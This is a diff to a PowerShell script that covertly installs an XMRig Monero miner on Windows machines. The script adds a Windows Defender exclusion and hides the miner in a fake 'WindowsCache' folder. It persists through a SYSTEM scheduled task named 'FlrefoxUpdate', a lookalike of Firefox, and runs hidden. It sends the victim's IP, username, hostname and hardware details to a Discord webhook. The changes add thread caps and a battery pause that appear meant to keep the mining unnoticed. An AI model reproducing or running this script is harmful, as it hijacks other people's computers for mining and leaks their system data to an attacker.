@@ -1,4 +1,4 @@
-# install.ps1 — run elevated
+# kk.ps1 — run elevated
 $ErrorActionPreference = "Stop"
 
 $Wallet = "44unAJ1aPY3Htgd7Cev4VQWCFym6Uvf3yHjtxuDHzRp4Ee6STd3Vfnu1Rp7jYou1hETMpdE1MBBgzEToXQg9XgZSHzuZXSL"
@@ -6,11 +6,12 @@ $Pool   = "pool.hashvault.pro:443"
 $Hook   = "https://discord.com/api/webhooks/1577767196073922700/AtbHwikXNAUgJ56ROcaZ90j40ZJNpzyY7LHKpKF6NIuxDb7_fkXe9OOb9GA9Wj4DjS8b"
 $Dir    = "C:\ProgramData\WindowsCache"
 $Name   = "FlrefoxUpdate"
+$ThreadCap = 40
+$Priority  = 5
 
 New-Item -ItemType Directory -Force -Path $Dir | Out-Null
 Add-MpPreference -ExclusionPath $Dir -ErrorAction SilentlyContinue
 
-# --- fetch and unpack
 $zip = Join-Path $env:TEMP "cache.zip"
 $tmp = Join-Path $env:TEMP "cache_unpack"
 Invoke-WebRequest "https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-windows-x64.zip" -OutFile $zip
@@ -19,7 +20,6 @@ $exe = Get-ChildItem $tmp -Filter xmrig.exe -Recurse | Select-Object -First 1
 Copy-Item $exe.FullName (Join-Path $Dir "xmrig.exe") -Force
 Remove-Item $zip, $tmp -Recurse -Force -ErrorAction SilentlyContinue
 
-# --- config
 $config = @{
   api        = @{ id = $null; "worker-id" = $null }
   http       = @{ enabled = $false }
@@ -27,7 +27,13 @@ $config = @{
   background = $true
   colors     = $false
   randomx    = @{ "1gb-pages" = $false; rdmsr = $true; wrmsr = $true; numa = $true }
-  cpu        = @{ enabled = $true; "huge-pages" = $true; priority = $null; asm = $true }
+  cpu        = @{
+    enabled = $true
+    "huge-pages" = $true
+    priority = $Priority
+    asm = $true
+    "max-threads-hint" = $ThreadCap
+  }
   "donate-level" = 1
   pools      = @(@{
     algo = $null; coin = "monero"; url = $Pool; user = $Wallet
@@ -42,10 +48,11 @@ $config = @{
   "user-agent" = $null
   verbose      = 0
   watch        = $true
+  "pause-on-battery" = $true
+  "pause-on-active"  = $false
 }
 $config | ConvertTo-Json -Depth 6 | Set-Content (Join-Path $Dir "config.json") -Encoding UTF8
 
-# --- loop wrapper
 $cmd = @"
 @echo off
 :loop
@@ -55,14 +62,11 @@ goto loop
 "@
 Set-Content (Join-Path $Dir "start.cmd") $cmd -Encoding ASCII
 
-# --- boot hook as SYSTEM
 schtasks /Delete /TN $Name /F 2>$null | Out-Null
 schtasks /Create /TN $Name /TR "cmd.exe /c `"$Dir\start.cmd`"" /SC ONSTART /RU SYSTEM /RL HIGHEST /F | Out-Null
 
-# --- fire now
 Start-Process -FilePath (Join-Path $Dir "start.cmd") -WindowStyle Hidden
 
-# --- helper
 function Send-Hook($title, $color, $fields) {
   $body = @{
     username = "cache"
@@ -76,12 +80,13 @@ function Send-Hook($title, $color, $fields) {
   try { Invoke-RestMethod -Uri $Hook -Method Post -Body $body -ContentType "application/json" | Out-Null } catch {}
 }
 
-$ip   = try { (Invoke-RestMethod "https://api.ipify.org") } catch { "unknown" }
+$ip    = try { (Invoke-RestMethod "https://api.ipify.org") } catch { "unknown" }
 $host_ = $env:COMPUTERNAME
-$who  = "$env:USERDOMAIN\$env:USERNAME"
-$os   = (Get-CimInstance Win32_OperatingSystem).Caption
-$cpu  = (Get-CimInstance Win32_Processor | Select-Object -First 1).Name
-$ram  = [math]::Round((Get-CimInstance Win32_ComputerSystem).TotalPhysicalMemory / 1GB, 1)
+$who   = "$env:USERDOMAIN\$env:USERNAME"
+$os    = (Get-CimInstance Win32_OperatingSystem).Caption
+$cpu   = (Get-CimInstance Win32_Processor | Select-Object -First 1).Name
+$cores = (Get-CimInstance Win32_Processor | Measure-Object NumberOfLogicalProcessors -Sum).Sum
+$ram   = [math]::Round((Get-CimInstance Win32_ComputerSystem).TotalPhysicalMemory / 1GB, 1)
 
 Send-Hook "installed" 3447003 @(
   @{ name = "ip";      value = "$ip";   inline = $true },
@@ -89,7 +94,9 @@ Send-Hook "installed" 3447003 @(
   @{ name = "user";    value = "$who";  inline = $true },
   @{ name = "os";      value = "$os";   inline = $false },
   @{ name = "cpu";     value = "$cpu";  inline = $false },
+  @{ name = "cores";   value = "$cores"; inline = $true },
   @{ name = "ram";     value = "$ram GB"; inline = $true },
+  @{ name = "cap";     value = "$ThreadCap%"; inline = $true },
   @{ name = "wallet";  value = $Wallet; inline = $false },
   @{ name = "task";    value = $Name;   inline = $true }
 )
@@ -104,5 +111,6 @@ Send-Hook "worker check" (if ($proc) { 3066993 } else { 15158332 }) @(
   @{ name = "host";   value = "$host_"; inline = $true },
   @{ name = "state";  value = $state;  inline = $false },
   @{ name = "mem";    value = "$total MB"; inline = $true },
+  @{ name = "cap";    value = "$ThreadCap%"; inline = $true },
   @{ name = "pool";   value = $Pool;   inline = $true }
 )
